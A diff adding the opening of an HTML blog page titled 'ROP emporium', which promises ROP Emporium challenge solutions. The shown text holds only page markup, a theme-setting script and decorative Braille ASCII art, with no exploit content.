@@ -1,0 +1,786 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ROP emporium | Achilla</title>
+    
+    <meta name="description" content="my solutions for the challenges of the ROP emporium series">
+    <link rel="stylesheet" href="/assets/css/style.css">
+    <script>
+        (function () {
+            var theme = localStorage.getItem('theme') || 'night';
+            document.documentElement.setAttribute('data-theme', theme);
+        })();
+    </script>
+</head>
+<body id="top">
+
+    <div class="corner-art corner-art-tl" aria-hidden="true">
+<pre class="ascii-corner-art">
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠴⠶⣄⡢⡀⠀⠀⠀⠀⠀⠀⢀⣤⣶⣶⣤⡀⠀⢀⡴⣊⣭⣽⣦⣤⣄⡀⠠⣄⠀⠀⠀⠀⢠⣴⣶⣶⣄⠀⣀⢔⣒⣓⣐⠒⠂⢄⡠⡀⠀⠀⠀⠀⢀⣀⡀
+⠀⠀⠀⠀⠀⠀⠀⠸⢯⠀⠀⠈⢿⣎⠳⣄⠀⠀⠀⠀⠘⠿⠗⠘⣿⣿⢤⣫⣾⠟⠉⠀⠈⠉⠻⣿⣦⡈⢧⡀⠀⠀⠀⠉⢉⣿⣿⠀⢰⠟⠉⣽⣿⠇⠀⠀⠈⢮⠰⢄⡀⠀⠈⠁⡿
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡔⡄⠀⠘⣿⡄⠈⠳⢤⣀⠀⠀⠀⣠⣾⣿⠏⣢⢿⠗⠋⠐⢦⢰⣿⣆⣼⣿⠇⠣⡙⠶⢤⣤⣤⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⡤⠄⠀⢸⠀⠀⠈⠑⠒⠉⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⢣⢻⡄⠀⣿⡇⠐⡄⠀⠈⠉⠛⠛⣛⣉⡀⠀⠀⠀⠀⠘⠧⠊⠀⠉⠉⠉⠁⠀⠀⠑⢄⠀⠀⠀⠛⢙⡆⠀⠀⠀⠀⠀⠀⠀⠑⠤⠔⠋⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⣀⡀⠀⠀⢸⠘⣷⠀⣿⡇⠀⠈⠢⡀⠀⠀⠀⠉⠀⣹⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠑⠢⠤⠔⠋⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢾⠁⠚⠀⢀⡎⠀⣿⡄⣿⡅⠀⠀⠐⢌⠐⠠⠤⠤⠚⠁⠀⠀⠀⣀⣠⣤⣤⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⣀⣀⣈⡒⠤⠔⠊⠀⠀⣿⢀⣿⡇⡄⠀⠀⠀⠑⢄⠀⠀⠀⠀⠀⢠⣾⡿⠟⠛⠛⠿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣠⣾⠟⠛⢿⣿⡆⠀⠀⠀⢰⡟⢨⣿⢰⠀⠀⠀⠀⠀⠀⠱⡀⠀⠀⠀⣾⣿⡁⠀⠀⠀⠀⠈⢻⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣿⣿⠀⠀⠘⠛⠁⠀⠀⢠⡿⠁⠈⣿⣷⡀⠀⠀⠀⠀⢀⣀⣈⢆⠀⠀⠈⠻⠷⠶⠄⠀⠀⠀⠀⣿⣿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠘⣿⣦⡀⠀⠀⠀⣀⡴⠟⢠⡄⠀⢿⣟⣇⠀⠀⠀⠀⠻⠇⠈⣧⠳⡀⠀⠀⠀⠀⠀⠀⠀⣀⡤⢼⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠈⠙⠛⠓⠒⠋⠉⠀⠀⡼⠀⠱⡘⢿⡜⢦⠀⠀⠀⠀⠀⢀⡿⠀⠱⡀⠀⠀⠀⠀⢠⠞⠁⠀⣼⣿⡿⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⠁⠀⠀⠹⡌⢻⣆⠙⠢⠄⡤⠴⠋⠁⠀⠀⠹⡄⠀⠀⠀⣾⠀⠀⣰⣿⢿⡗⣸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⣠⡾⠋⠀⡤⠤⡄⠀⢹⠀⠙⠷⣤⡀⠀⠀⠀⠀⠀⠀⠀⢳⠀⠀⠀⠸⣠⣼⡿⠋⠀⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢠⡾⠋⠀⠀⠘⣇⠀⠁⣠⠟⠀⠀⠀⠈⠙⠳⢦⣄⣀⣀⠀⠀⣈⣆⣤⡴⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="corner-art corner-art-tr" aria-hidden="true">
+<pre class="ascii-corner-art">
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠴⠶⣄⡢⡀⠀⠀⠀⠀⠀⠀⢀⣤⣶⣶⣤⡀⠀⢀⡴⣊⣭⣽⣦⣤⣄⡀⠠⣄⠀⠀⠀⠀⢠⣴⣶⣶⣄⠀⣀⢔⣒⣓⣐⠒⠂⢄⡠⡀⠀⠀⠀⠀⢀⣀⡀
+⠀⠀⠀⠀⠀⠀⠀⠸⢯⠀⠀⠈⢿⣎⠳⣄⠀⠀⠀⠀⠘⠿⠗⠘⣿⣿⢤⣫⣾⠟⠉⠀⠈⠉⠻⣿⣦⡈⢧⡀⠀⠀⠀⠉⢉⣿⣿⠀⢰⠟⠉⣽⣿⠇⠀⠀⠈⢮⠰⢄⡀⠀⠈⠁⡿
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡔⡄⠀⠘⣿⡄⠈⠳⢤⣀⠀⠀⠀⣠⣾⣿⠏⣢⢿⠗⠋⠐⢦⢰⣿⣆⣼⣿⠇⠣⡙⠶⢤⣤⣤⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⡤⠄⠀⢸⠀⠀⠈⠑⠒⠉⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⢣⢻⡄⠀⣿⡇⠐⡄⠀⠈⠉⠛⠛⣛⣉⡀⠀⠀⠀⠀⠘⠧⠊⠀⠉⠉⠉⠁⠀⠀⠑⢄⠀⠀⠀⠛⢙⡆⠀⠀⠀⠀⠀⠀⠀⠑⠤⠔⠋⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⣀⡀⠀⠀⢸⠘⣷⠀⣿⡇⠀⠈⠢⡀⠀⠀⠀⠉⠀⣹⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠑⠢⠤⠔⠋⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢾⠁⠚⠀⢀⡎⠀⣿⡄⣿⡅⠀⠀⠐⢌⠐⠠⠤⠤⠚⠁⠀⠀⠀⣀⣠⣤⣤⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⣀⣀⣈⡒⠤⠔⠊⠀⠀⣿⢀⣿⡇⡄⠀⠀⠀⠑⢄⠀⠀⠀⠀⠀⢠⣾⡿⠟⠛⠛⠿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣠⣾⠟⠛⢿⣿⡆⠀⠀⠀⢰⡟⢨⣿⢰⠀⠀⠀⠀⠀⠀⠱⡀⠀⠀⠀⣾⣿⡁⠀⠀⠀⠀⠈⢻⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣿⣿⠀⠀⠘⠛⠁⠀⠀⢠⡿⠁⠈⣿⣷⡀⠀⠀⠀⠀⢀⣀⣈⢆⠀⠀⠈⠻⠷⠶⠄⠀⠀⠀⠀⣿⣿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠘⣿⣦⡀⠀⠀⠀⣀⡴⠟⢠⡄⠀⢿⣟⣇⠀⠀⠀⠀⠻⠇⠈⣧⠳⡀⠀⠀⠀⠀⠀⠀⠀⣀⡤⢼⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠈⠙⠛⠓⠒⠋⠉⠀⠀⡼⠀⠱⡘⢿⡜⢦⠀⠀⠀⠀⠀⢀⡿⠀⠱⡀⠀⠀⠀⠀⢠⠞⠁⠀⣼⣿⡿⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⠁⠀⠀⠹⡌⢻⣆⠙⠢⠄⡤⠴⠋⠁⠀⠀⠹⡄⠀⠀⠀⣾⠀⠀⣰⣿⢿⡗⣸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⣠⡾⠋⠀⡤⠤⡄⠀⢹⠀⠙⠷⣤⡀⠀⠀⠀⠀⠀⠀⠀⢳⠀⠀⠀⠸⣠⣼⡿⠋⠀⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢠⡾⠋⠀⠀⠘⣇⠀⠁⣠⠟⠀⠀⠀⠈⠙⠳⢦⣄⣀⣀⠀⠀⣈⣆⣤⡴⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⢠⡿⠁⠀⠀⠀⠀⠀⠉⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠉⠉⠉⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣾⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⠀⠀⠀⠀⠀⠀⣠⣴⣦⣤⣀⠀⠀⠀⠀⠀⢀⡀⢀⡀⠀⠀⠀⠀⡟⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⣿⣾⠀⠀⠀⢀⢀⡿⠟⠀⠹⣿⣇⠀⠀⠀⣰⠁⠀⠀⠀⠀⠀⠀⣸⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠘⣿⡣⡀⠀⠘⠀⡽⠀⠀⢀⣿⡟⠀⠀⠀⠳⡀⠀⠀⠀⠀⠀⡰⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠈⠻⣮⣍⡀⠉⠀⢀⣠⡾⠟⠀⠀⠀⠀⠀⠁⠢⠤⠤⠔⠊⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠪⣍⣉⠉⠉⣡⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⢤⣱⠙⢷⡒⠀⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢻⣦⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⣴⡶⠄⠀⢿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠰⣿⡇⠀⠀⠀⣾⡏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠙⠿⠦⠤⢞⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠔⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⡜⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠘⡃⠀⠀⣤⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠱⢄⣀⡸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+</pre>
+</div>
+    <div class="corner-art corner-art-br" aria-hidden="true">
+<pre class="ascii-corner-art">
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠴⠶⣄⡢⡀⠀⠀⠀⠀⠀⠀⢀⣤⣶⣶⣤⡀⠀⢀⡴⣊⣭⣽⣦⣤⣄⡀⠠⣄⠀⠀⠀⠀⢠⣴⣶⣶⣄⠀⣀⢔⣒⣓⣐⠒⠂⢄⡠⡀⠀⠀⠀⠀⢀⣀⡀
+⠀⠀⠀⠀⠀⠀⠀⠸⢯⠀⠀⠈⢿⣎⠳⣄⠀⠀⠀⠀⠘⠿⠗⠘⣿⣿⢤⣫⣾⠟⠉⠀⠈⠉⠻⣿⣦⡈⢧⡀⠀⠀⠀⠉⢉⣿⣿⠀⢰⠟⠉⣽⣿⠇⠀⠀⠈⢮⠰⢄⡀⠀⠈⠁⡿
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⡔⡄⠀⠘⣿⡄⠈⠳⢤⣀⠀⠀⠀⣠⣾⣿⠏⣢⢿⠗⠋⠐⢦⢰⣿⣆⣼⣿⠇⠣⡙⠶⢤⣤⣤⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⡤⠄⠀⢸⠀⠀⠈⠑⠒⠉⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⢣⢻⡄⠀⣿⡇⠐⡄⠀⠈⠉⠛⠛⣛⣉⡀⠀⠀⠀⠀⠘⠧⠊⠀⠉⠉⠉⠁⠀⠀⠑⢄⠀⠀⠀⠛⢙⡆⠀⠀⠀⠀⠀⠀⠀⠑⠤⠔⠋⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⣀⡀⠀⠀⢸⠘⣷⠀⣿⡇⠀⠈⠢⡀⠀⠀⠀⠉⠀⣹⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠑⠢⠤⠔⠋⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢾⠁⠚⠀⢀⡎⠀⣿⡄⣿⡅⠀⠀⠐⢌⠐⠠⠤⠤⠚⠁⠀⠀⠀⣀⣠⣤⣤⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⣀⣀⣈⡒⠤⠔⠊⠀⠀⣿⢀⣿⡇⡄⠀⠀⠀⠑⢄⠀⠀⠀⠀⠀⢠⣾⡿⠟⠛⠛⠿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣠⣾⠟⠛⢿⣿⡆⠀⠀⠀⢰⡟⢨⣿⢰⠀⠀⠀⠀⠀⠀⠱⡀⠀⠀⠀⣾⣿⡁⠀⠀⠀⠀⠈⢻⣿⣧⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⣿⣿⠀⠀⠘⠛⠁⠀⠀⢠⡿⠁⠈⣿⣷⡀⠀⠀⠀⠀⢀⣀⣈⢆⠀⠀⠈⠻⠷⠶⠄⠀⠀⠀⠀⣿⣿⣇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠘⣿⣦⡀⠀⠀⠀⣀⡴⠟⢠⡄⠀⢿⣟⣇⠀⠀⠀⠀⠻⠇⠈⣧⠳⡀⠀⠀⠀⠀⠀⠀⠀⣀⡤⢼⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠈⠙⠛⠓⠒⠋⠉⠀⠀⡼⠀⠱⡘⢿⡜⢦⠀⠀⠀⠀⠀⢀⡿⠀⠱⡀⠀⠀⠀⠀⢠⠞⠁⠀⣼⣿⡿⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⠁⠀⠀⠹⡌⢻⣆⠙⠢⠄⡤⠴⠋⠁⠀⠀⠹⡄⠀⠀⠀⣾⠀⠀⣰⣿⢿⡗⣸⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⣠⡾⠋⠀⡤⠤⡄⠀⢹⠀⠙⠷⣤⡀⠀⠀⠀⠀⠀⠀⠀⢳⠀⠀⠀⠸⣠⣼⡿⠋⠀⠉⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⢠⡾⠋⠀⠀⠘⣇⠀⠁⣠⠟⠀⠀⠀⠈⠙⠳⢦⣄⣀⣀⠀⠀⣈⣆⣤⡴⣾⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
